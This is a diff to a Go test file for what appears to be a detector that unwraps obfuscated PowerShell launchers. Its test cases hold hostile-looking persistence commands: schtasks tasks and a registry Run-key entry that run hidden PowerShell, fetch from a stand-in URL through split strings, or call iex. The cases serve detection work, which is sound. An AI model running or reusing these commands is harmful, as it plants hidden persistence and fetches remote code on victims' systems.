@@ -107,5 +107,13 @@ func TestRunQuotedLauncher(t *testing.T) {
 		{`iex 'ls'; schtasks /create /tr "powershell -c iwr ('ht'+'tp://example.com/5')"`, layers + `[iex: "ls"]`, url},
 		{`schtasks /create /tn Backup /tr "powershell -File C:\backup.ps1" /sc daily`, ``, nil},
 		{`Write-Host "powershell -c iwr ('ht'+'tp://example.com/5') loads it"`, ``, []string{"example.com"}},
+		{`schtasks /create /tn "PowerShell updater" /tr "powershell -c iex ('who'+'ami')"`, `[launcher (ps): "iex ('who'+'ami')"][iex: "whoami"]`, nil},
+		{`schtasks /create /tn U /tr "cmd /c powershell -w hidden -c iwr ('ht'+'tp://example.com/5')"`, strings.Replace(layers, "(ps)", "(cmd)", 1), url},
+		// PowerShell ends the string at \", so the line folds first.
+		{`reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v U /d "powershell -w hidden -c \"iwr ('ht'+'tp://example.com/5')\"" /f`,
+			`[fold: "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v U /d \"powershell -w hidden -c \\\"iwr ('http://example.com/5')\\\"\" /f"][launcher (ps): "iwr ('http://example.com/5')"]`, url},
+		{`schtasks /create /tn U /tr "cmd /c copy a b" /sc daily`, ``, nil},
+		{`Register-ScheduledTask -TaskName "PowerShell Update-Help weekly"`, ``, nil},
+		{`Write-Verbose -Message "PowerShell $($PSVersionTable.PSVersion) found"`, ``, nil},
 	})
 }
